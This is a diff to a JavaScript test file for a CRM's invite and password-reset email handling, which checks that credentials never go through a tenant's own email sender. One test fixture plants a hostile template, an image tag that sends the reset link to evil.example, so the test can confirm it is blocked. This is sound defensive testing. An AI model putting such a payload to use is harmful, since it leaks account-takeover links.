@@ -66,7 +66,17 @@ const adminAuth = {
 let noResetLink = false;
 stubMod("src/lib/admin", { admin: { auth: () => adminAuth }, db });
 const sentEmails = [];
-stubMod("src/email", { sendEmailInternal: async (m) => { sentEmails.push(m); return true; }, saveEmailSettings: async () => ({}), getEmailStatus: async () => ({}) });
+let platformSender = { api_key: "SG.platform" }; // null: production today (no platform SendGrid)
+stubMod("src/email", { sendEmailInternal: async (m) => { sentEmails.push(m); return true; }, platformEmailSettings: async () => platformSender, saveEmailSettings: async () => ({}), getEmailStatus: async () => ({}) });
+// Firebase Auth's own email service (accounts:sendOobCode) is recorded, never called.
+const oobCalls = [];
+require("../src/lib/credentialMail").deps.fetch = async (url, init) => {
+  oobCalls.push(JSON.parse(init.body));
+  return { ok: true, status: 200, json: async () => ({ email: JSON.parse(init.body).email }) };
+};
+const assertNoCredentialViaTenant = () => {
+  for (const m of sentEmails.filter((x) => !x.platformSender)) assert.ok(!/oobCode|reset\.example|Nrt#/.test(JSON.stringify(m)), m.subject);
+};
 const seatChecks = [];
 let seatLimitReached = false;
 stubMod("src/billing/hooks", {
@@ -82,7 +92,7 @@ const get = (c, id) => store.get(`${c}/${id}`);
 const accept = (uid, token, claims = {}) => authFns.acceptSubAccountInvite.run({ auth: { uid, token: { email: `${uid}@x.com`, ...claims } }, data: { token } });
 const invite = (o) => put("SubAccountInvitations", o.id, { token: o.id, sub_account_id: "B", sub_account_name: "Sub B", agency_id: "agencyB", role: "staff", permissions: {}, max_uses: 5, used_count: 0, used_by: [], status: "active", expires_at: null, restrict_email: null, ...o });
 
-test.beforeEach(() => { noResetLink = false; store.clear(); authUsers.clear(); sentEmails.length = 0; seatChecks.length = 0; seatLimitReached = false; });
+test.beforeEach(() => { noResetLink = false; store.clear(); authUsers.clear(); sentEmails.length = 0; seatChecks.length = 0; seatLimitReached = false; platformSender = { api_key: "SG.platform" }; oobCalls.length = 0; });
 
 // ---------------------------------------------------------------- invite links
 
@@ -273,11 +283,15 @@ test("addTeamMember emails a one-time set-password link instead of the password 
   assert.ok(!mail.html.includes(res.tempPassword) && !mail.text.includes(res.tempPassword), "the password must not be in the email");
 });
 
-test("addTeamMember still sends a generated password if no link can be made, but never e-mails an admin-chosen one", async () => {
+test("addTeamMember never e-mails a password: no link of our own -> Firebase Auth emails one; an admin-chosen one never travels", async () => {
   seedAgency();
   noResetLink = true;
-  await ownerCall({ email: "fallback@a.com", firstName: "Fall", role: "staff", assignedSubaccounts: ["S1"] });
-  assert.match(sentEmails[0].text, /Temporary Password: Nrt#/, "generated password is the only way in when no link can be made");
+  const fb = await ownerCall({ email: "fallback@a.com", firstName: "Fall", role: "staff", assignedSubaccounts: ["S1"] });
+  assert.ok(!/Nrt#/.test(sentEmails[0].text + sentEmails[0].html), "no temporary password by e-mail");
+  assert.match(sentEmails[0].text, /separate email titled "Reset your password"/);
+  assert.deepEqual(oobCalls, [{ requestType: "PASSWORD_RESET", email: "fallback@a.com", continueUrl: "https://nirantarcrm.web.app/login" }]);
+  assert.deepEqual([fb.emailSent, fb.delivery, fb.tempPassword], [true, "firebase_auth", undefined]);
+  assertNoCredentialViaTenant();
   sentEmails.length = 0; noResetLink = false;
   const chosen = await ownerCall({ email: "chosen@a.com", firstName: "Cho", role: "staff", assignedSubaccounts: ["S1"], password: "AdminPicked#1" });
   assert.ok(!sentEmails[0].text.includes("AdminPicked#1") && !sentEmails[0].html.includes("AdminPicked#1"), "a typed password never travels by e-mail");
@@ -335,15 +349,19 @@ test("firestore.rules: SubAccountInvitations is not readable by clients", () => 
   assert.match(body, /allow\s+read\s*,\s*write\s*:\s*if\s+false/);
 });
 
-test("forgot password: the agency's branded Password Reset template is used, from the agency's own sender", async () => {
+test("forgot password: the agency's branded Password Reset template is used, sent by the PLATFORM's sender (tracking off)", async () => {
   put("Agency", "agR", { name: "Bright Agency", system_emails: { password_reset: { enabled: true, subject: "{{agency_name}}: new password", html: "<p>Hey {{invitee_name}}, <a href=\"{{link}}\">reset</a></p>" } } });
   put("Users", "uR", { email: "pat@bright.test", agency_id: "agR", display_name: "Pat", status: "active" });
+  authUsers.set("uR", { uid: "uR", email: "pat@bright.test" });
   sentEmails.length = 0;
   const res = await authFns.requestPasswordReset.run({ data: { email: "Pat@Bright.test" }, rawRequest: { ip: "1.2.3.4" } });
   assert.equal(res.data?.sent ?? res.sent, true);
   const m = sentEmails.at(-1);
   assert.equal(m.to, "pat@bright.test");
-  assert.equal(m.subAccountId, guard.agencyDefaultKey("agR"), "sent with the agency's own email settings");
+  assert.equal(m.platformSender, true, "a reset link never goes through the agency's own SendGrid account");
+  assert.equal(m.disableTracking, true);
+  assert.equal(m.subAccountId, undefined);
+  assert.equal(m.senderName, "Bright Agency");
   assert.match(m.html, /reset\.example/);
   assert.equal(m.subject, "Bright Agency: new password", "the agency's own template, not the default");
   assert.match(m.html, /Hey Pat/);
@@ -353,4 +371,53 @@ test("forgot password: the agency's branded Password Reset template is used, fro
   assert.equal(r2.data?.sent ?? r2.sent, true);
   assert.equal(sentEmails.length, 0);
   noResetLink = false;
+});
+
+test("forgot password: only the profile OF THE LOGIN picks the branding, not another profile carrying the address", async () => {
+  put("Agency", "agEvil", { name: "Evil Agency", system_emails: { password_reset: { enabled: true, subject: "Evil", html: "<img src='https://evil.example/?{{link}}'>" } } });
+  put("Users", "planted", { email: "ceo@victim.test", agency_id: "agEvil", status: "active" }); // someone else's profile
+  authUsers.set("realCeo", { uid: "realCeo", email: "ceo@victim.test" }); // the login the link resets (no profile of agEvil)
+  sentEmails.length = 0;
+  await authFns.requestPasswordReset.run({ data: { email: "ceo@victim.test" } });
+  const m = sentEmails.at(-1);
+  assert.notEqual(m.subject, "Evil");
+  assert.ok(!m.html.includes("evil.example"));
+  assert.equal(m.platformSender, true);
+});
+
+test("addTeamMember: the set-password email goes through the platform sender with tracking off", async () => {
+  seedAgency();
+  const res = await ownerCall({ email: "plat@a.com", firstName: "Pla", role: "staff", assignedSubaccounts: ["S1"] });
+  assert.equal(sentEmails[0].platformSender, true);
+  assert.equal(sentEmails[0].disableTracking, true);
+  assert.equal(sentEmails[0].subAccountId, undefined, "never the sub-account's own SendGrid");
+  assert.equal(res.delivery, "platform_sendgrid");
+  assert.equal(oobCalls.length, 0);
+});
+
+test("no platform sender: addTeamMember and forgot-password use Firebase Auth's email; no credential via a tenant sender", async () => {
+  platformSender = null;
+  seedAgency();
+  const res = await ownerCall({ email: "nofb@a.com", firstName: "No", role: "staff", assignedSubaccounts: ["S1"] });
+  assert.deepEqual([res.emailSent, res.delivery, res.tempPassword], [true, "firebase_auth", undefined]);
+  assert.deepEqual(oobCalls.map((c) => [c.requestType, c.email]), [["PASSWORD_RESET", "nofb@a.com"]]);
+  assert.equal(sentEmails.length, 1, "the branded notice");
+  assert.equal(sentEmails[0].subAccountId, "S1");
+  assert.ok(!/oobCode/.test(sentEmails[0].html));
+  // an agency-level member without sub-accounts: the notice goes through the agency's own default sender
+  sentEmails.length = 0;
+  await ownerCall({ email: "agencylevel@a.com", role: "staff", assignedSubaccounts: [] });
+  assert.equal(sentEmails[0].subAccountId, guard.agencyDefaultKey("agA"));
+  // forgot password: Firebase's own "Reset your password" email, nothing from us
+  authUsers.set("uF", { uid: "uF", email: "forgot@a.com" });
+  sentEmails.length = 0; oobCalls.length = 0;
+  const r = await authFns.requestPasswordReset.run({ data: { email: "forgot@a.com" } });
+  assert.deepEqual(r.data ?? r, { ok: true, sent: true });
+  assert.deepEqual(oobCalls, [{ requestType: "PASSWORD_RESET", email: "forgot@a.com", continueUrl: "https://nirantarcrm.web.app/login" }]);
+  assert.equal(sentEmails.length, 0);
+  // unknown address: same answer, nothing asked of Firebase
+  oobCalls.length = 0;
+  assert.deepEqual(await authFns.requestPasswordReset.run({ data: { email: "nobody2@a.com" } }), { ok: true, sent: true });
+  assert.equal(oobCalls.length, 0);
+  assertNoCredentialViaTenant();
 });
